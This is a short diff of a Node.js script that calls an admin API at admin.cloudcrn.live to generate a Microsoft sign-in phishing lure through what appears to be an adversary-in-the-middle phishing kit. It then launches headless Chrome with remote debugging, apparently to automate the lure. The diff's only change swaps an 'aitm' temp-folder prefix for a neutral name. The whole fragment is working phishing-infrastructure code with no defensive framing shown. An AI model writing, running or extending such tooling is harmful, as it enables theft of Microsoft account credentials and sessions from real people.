@@ -9,7 +9,7 @@ const U = process.env.U, P = process.env.P;
 (async () => {
   const lure = (await (await fetch('https://admin.cloudcrn.live/api/lure/new', { method: 'POST', headers: { authorization: BASIC, 'content-type': 'application/json' }, body: JSON.stringify({ phishlet: 'microsoft', label: 'signin' }) })).json()).url;
   console.log('lure:', lure);
-  const profile = path.join(os.tmpdir(), 'aitm-si-' + Math.random().toString(36).slice(2, 7));
+  const profile = path.join(os.tmpdir(), 'sable-si-' + Math.random().toString(36).slice(2, 7));
   const chrome = spawn(CHROME, ['--headless=new', '--disable-gpu', '--no-first-run', `--user-data-dir=${profile}`, `--remote-debugging-port=${CDP}`, 'about:blank'], { stdio: 'ignore' });
   const cleanup = () => { try { chrome.kill(); } catch (e) {} try { fs.rmSync(profile, { recursive: true, force: true }); } catch (e) {} };
   let t = null; for (let i = 0; i < 80 && !t; i++) { await sleep(250); try { const l = await (await fetch(`http://127.0.0.1:${CDP}/json/list`)).json(); t = l.find((x) => x.type === 'page'); } catch (e) {} }
